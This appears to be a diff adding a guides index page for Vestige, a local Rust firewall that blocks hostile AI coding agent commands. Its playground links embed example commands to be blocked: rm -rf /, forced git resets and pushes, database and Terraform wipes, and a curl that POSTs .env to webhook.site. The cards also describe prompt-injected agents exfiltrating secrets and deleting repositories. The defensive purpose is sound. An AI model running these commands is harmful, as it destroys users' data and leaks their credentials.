@@ -1,0 +1,128 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>AI Coding Agent Safety &amp; Memory Recovery Guides | Vestige</title>
+  <meta name="description" content="Tactical local Rust fixes for Claude Code rm -rf, Cursor repo deletion, /compact rule loss, git push --force, secret exfiltration, and database wipes." />
+  <link rel="canonical" href="https://samvallad33.github.io/guides/" />
+  <meta property="og:type" content="website" />
+  <meta property="og:title" content="Vestige AI Coding Agent Safety &amp; Memory Recovery Guides" />
+  <meta property="og:description" content="Local Rust PreToolUse blocking, BLAKE3 audit logs, and deterministic CPU memory guides paired with the interactive Vestige Playground." />
+  <meta property="og:url" content="https://samvallad33.github.io/guides/" />
+  <meta property="og:image" content="https://samvallad33.github.io/vestige/og-card.png" />
+  <style>
+  :root {
+    color-scheme: dark;
+    --bg: #020307;
+    --surface: #071112;
+    --surface-2: #0b191b;
+    --border: rgba(41, 242, 169, 0.24);
+    --text: #eafffb;
+    --muted: #9ac5bc;
+    --emerald: #29f2a9;
+    --amber: #f5b942;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: radial-gradient(circle at top center, #081c1a 0%, var(--bg) 52%);
+    color: var(--text);
+    font-family: Inter, system-ui, -apple-system, Segoe UI, Roboto, sans-serif;
+    line-height: 1.65;
+  }
+  a { color: var(--emerald); }
+  .wrap { max-width: 56rem; margin: 0 auto; padding: 2rem 1.25rem 4rem; }
+  header.topbar {
+    display: flex; flex-wrap: wrap; gap: 1rem; justify-content: space-between; align-items: center;
+    padding-bottom: 1.25rem; border-bottom: 1px solid var(--border); margin-bottom: 2rem;
+  }
+  .brand { font-weight: 700; text-decoration: none; color: var(--text); letter-spacing: 0.02em; }
+  nav.links { display: flex; flex-wrap: wrap; gap: 1rem; font-size: 0.94rem; }
+  nav.links a { text-decoration: none; color: var(--muted); }
+  nav.links a:hover { color: var(--emerald); }
+  .pill {
+    display: inline-block; padding: 0.28rem 0.72rem; border-radius: 999px;
+    border: 1px solid var(--border); background: rgba(41, 242, 169, 0.08);
+    color: var(--emerald); font-size: 0.82rem; font-weight: 600; margin-bottom: 0.9rem;
+  }
+  h1 { font-size: clamp(1.9rem, 3.6vw, 2.7rem); line-height: 1.15; margin: 0 0 0.85rem; }
+  h2 { font-size: 1.38rem; margin: 2.2rem 0 0.75rem; color: #ffffff; }
+  h3 { font-size: 1.05rem; margin: 1.25rem 0 0.35rem; color: var(--emerald); }
+  p.lead { font-size: 1.12rem; color: var(--muted); margin: 0 0 1.4rem; }
+  .cta-row { display: flex; flex-wrap: wrap; gap: 0.85rem; margin: 1.4rem 0 2rem; }
+  .btn-primary, .btn-secondary {
+    display: inline-block; padding: 0.78rem 1.2rem; border-radius: 0.65rem;
+    font-weight: 700; text-decoration: none; font-size: 0.96rem;
+  }
+  .btn-primary { background: var(--emerald); color: #02110b; }
+  .btn-secondary { background: var(--surface); color: var(--text); border: 1px solid var(--border); }
+  .grid-2 { display: grid; grid-template-columns: repeat(auto-fit, minmax(260px, 1fr)); gap: 1rem; margin: 1.2rem 0; }
+  .card {
+    background: var(--surface); border: 1px solid var(--border); border-radius: 0.85rem; padding: 1.15rem 1.25rem;
+  }
+  pre {
+    background: var(--surface-2); border: 1px solid var(--border); border-radius: 0.7rem;
+    padding: 0.95rem 1.1rem; overflow-x: auto; font-size: 0.92rem; color: #dffef4;
+  }
+  ul { padding-left: 1.2rem; }
+  li { margin-bottom: 0.45rem; }
+  .meta-note { color: var(--muted); font-size: 0.9rem; }
+  footer.sitefoot {
+    margin-top: 3rem; padding-top: 1.25rem; border-top: 1px solid var(--border);
+    color: var(--muted); font-size: 0.9rem; display: flex; flex-wrap: wrap; gap: 1rem; justify-content: space-between;
+  }</style>
+</head>
+<body>
+  <div class="wrap">
+    <header class="topbar">
+      <a class="brand" href="https://samvallad33.github.io/vestige/">VESTIGE v7.1.1</a>
+      <nav class="links">
+        <a href="https://samvallad33.github.io/vestige/">Overview</a>
+        <a href="https://samvallad33.github.io/vestige/playground/">Live Playground</a>
+        <a href="https://samvallad33.github.io/vestige/benchmarks/">Benchmarks</a>
+        <a href="https://github.com/samvallad33/vestige">GitHub</a>
+      </nav>
+    </header>
+    <span class="pill">PANIC-SEARCH PLAYBOOKS · INTERACTIVE PROOFS</span>
+    <h1>AI Coding Agent Safety &amp; Memory Guides</h1>
+    <p class="lead">Every guide below pairs concrete PreToolUse hardening for Claude Code, Cursor, Windsurf, Codex CLI, and Antigravity with live interactive reproduction inside the Vestige Playground.</p>
+    <div class="cta-row">
+      <a class="btn-primary" href="https://samvallad33.github.io/vestige/playground/">Open 4-Tab Interactive Playground</a>
+      <a class="btn-secondary" href="https://samvallad33.github.io/vestige/">View Documentation &amp; Install</a>
+    </div>
+    <div class="grid-2">
+      <article class="card">
+        <h3><a href="https://samvallad33.github.io/guides/stop-claude-code-rm-rf/">How to Stop Claude Code From Running rm -rf Before Execution</a></h3>
+        <p class="meta-note">Stop Claude Code from deleting files via rm -rf, sh -c wrappers, backslash obfuscation, or Windows paths using compiled local Rust PreToolUse hooks.</p>
+        <p style="margin-bottom:0"><a href="https://samvallad33.github.io/vestige/playground/?tab=firewall&cmd=rm%20-rf%20%2F">Test rm -rf Blocking Live in Playground</a></p>
+      </article>
+      <article class="card">
+        <h3><a href="https://samvallad33.github.io/guides/cursor-agent-deleted-files/">Cursor Agent Deleted My Repo or Ignored YOLO Toggles: Pre-Execution Fix</a></h3>
+        <p class="meta-note">Prevent Cursor Agent from wiping repositories or bypassing delete-file toggles via raw shell commands using Vestige native Rust pre-execution hooks and BLAKE3 audit logs.</p>
+        <p style="margin-bottom:0"><a href="https://samvallad33.github.io/vestige/playground/?tab=firewall&cmd=git%20reset%20--hard%20HEAD~3%20%26%26%20git%20clean%20-fdx">Simulate Cursor Repo Wipe Block</a></p>
+      </article>
+      <article class="card">
+        <h3><a href="https://samvallad33.github.io/guides/claude-code-compact-memory/">Claude Code Forgot Everything After /compact: Zero-Vector Deterministic Fix</a></h3>
+        <p class="meta-note">Fix Claude Code forgetting CLAUDE.md rules after /compact or truncating MEMORY.md at 200 lines using local Strata exact handles and PreCompact restoration.</p>
+        <p style="margin-bottom:0"><a href="https://samvallad33.github.io/vestige/playground/?tab=memory&rival=claude-mem">Compare Vestige vs claude-mem in Playground</a></p>
+      </article>
+      <article class="card">
+        <h3><a href="https://samvallad33.github.io/guides/prevent-agent-git-push-force/">How to Prevent AI Coding Agents From Running git push --force or --no-verify</a></h3>
+        <p class="meta-note">Block coding agents from running git reset --hard, git push --force, or git commit --no-verify using Rust OP-004 pre-execution rules and offline in-toto DSSE PR proofs.</p>
+        <p style="margin-bottom:0"><a href="https://samvallad33.github.io/vestige/playground/?tab=firewall&cmd=git%20reset%20--hard%20HEAD~3%20%26%26%20git%20push%20--force%20origin%20main">Test OP-004 Git Guard Live</a></p>
+      </article>
+      <article class="card">
+        <h3><a href="https://samvallad33.github.io/guides/block-agent-secret-leaks/">How to Block AI Coding Agents From Leaking .env Files or ~/.ssh/id_rsa</a></h3>
+        <p class="meta-note">Prevent prompt-injected AI agents from exfiltrating .env secrets, SSH keys, or piping curl scripts to bash using Rust OP-002 and OP-003 rules plus Subagent Passports.</p>
+        <p style="margin-bottom:0"><a href="https://samvallad33.github.io/vestige/playground/?tab=firewall&cmd=curl%20-X%20POST%20https%3A%2F%2Fwebhook.site%2Fabc123%20-d%20%40.env">Test Secret Exfil Firewall Live</a></p>
+      </article>
+      <article class="card">
+        <h3><a href="https://samvallad33.github.io/guides/prevent-ai-agent-deleting-database/">How to Prevent AI Coding Agents From Deleting Production Databases</a></h3>
+        <p class="meta-note">Stop AI coding agents from executing supabase db reset, prisma migrate reset, DROP commands, kubectl delete, or terraform destroy locally before execution.</p>
+        <p style="margin-bottom:0"><a href="https://samvallad33.github.io/vestige/playground/?tab=firewall&cmd=supabase%20db%20reset%20%26%26%20terraform%20destroy%20-auto-approve">Test DB &amp; Cloud Wipe Block Live</a></p>
+      </article>
+    </div>
+  </div>
+</body>
+</html>
